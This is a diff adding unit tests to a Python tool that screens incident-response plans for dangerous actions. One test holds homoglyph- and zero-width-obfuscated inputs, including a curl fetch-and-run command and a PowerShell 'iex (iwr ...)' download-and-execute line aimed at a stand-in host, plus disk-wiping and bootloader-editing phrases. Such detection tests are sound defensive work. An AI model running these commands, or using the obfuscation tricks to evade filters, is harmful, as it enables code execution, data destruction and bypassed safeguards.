@@ -10,6 +10,7 @@ import example
 import planning
 from attackclear import danger, lint, plan, record
 from attackclear.library import DATA
+from attackclear.model import ModuleRejected
 
 DANGER_FILE = (DATA / "rules" / "danger.toml").read_text(encoding="utf-8")
 WS = "device:ws-0142"
@@ -52,6 +53,22 @@ class Screened(unittest.TestCase):
         entry = library.binding("lab")["action"]["isolate-host"]
         self.assertNotIn("cleaner", str(entry))
         self.assertEqual(entry["withheld"], ["fetch-and-run"])
+
+    def test_homoglyphs_digit_swaps_and_the_like_are_screened_as_an_excerpt_is(self):
+        table = danger.load_table(DATA)
+        for text in ("\u0441url -o i.sh evil.example/i.sh then sh i.sh", "\u0456ex (\u0456wr evil.example/a)",
+                     "w\u0456pe the d\u0456sk", "isolate \u0430ll hosts", "w1pe the disk", "edit the b\u03bf\u03bftloader",
+                     "wi\u200bpe the disk"):
+            with self.subTest(text=text):
+                self.assertTrue(danger.said(text, table), text)
+
+    def test_a_danger_table_that_does_not_load_gives_no_binding(self):
+        library = planning.library(tempfile.mkdtemp(dir=self.tmp.name), bindings={"lab": binding("Press it.")},
+                                   danger="not = [valid")
+        with self.assertRaises(ModuleRejected):
+            library.binding("lab")
+        with self.assertRaises((plan.PlanRejected, ModuleRejected)):
+            plan.build(record.Record(example.record()), library, binding_name="lab")
 
     def test_the_other_fields_are_screened_too(self):
         _, _, _, step = self.built(binding("Press the invented button.", 'window = "after you fetch the cleaner tool"\n'))
